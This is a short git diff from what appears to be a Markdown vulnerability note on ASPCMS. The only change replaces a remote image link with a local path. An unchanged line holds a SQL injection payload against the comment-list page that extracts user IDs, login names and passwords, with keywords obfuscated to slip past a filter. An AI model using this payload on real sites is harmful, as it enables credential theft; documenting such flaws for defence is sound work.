@@ -14,4 +14,4 @@ app="ASPCMS"
 /plug/comment/commentList.asp?id=-1%20unmasterion%20semasterlect%20top%201%20UserID,GroupID,LoginName,Password,now(),null,1%20%20frmasterom%20{prefix}user
 ```
 
-![image-20240619131305272](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408011120340.png)
+![image-20240619131305272](images/AW6UB202408011120340.png)
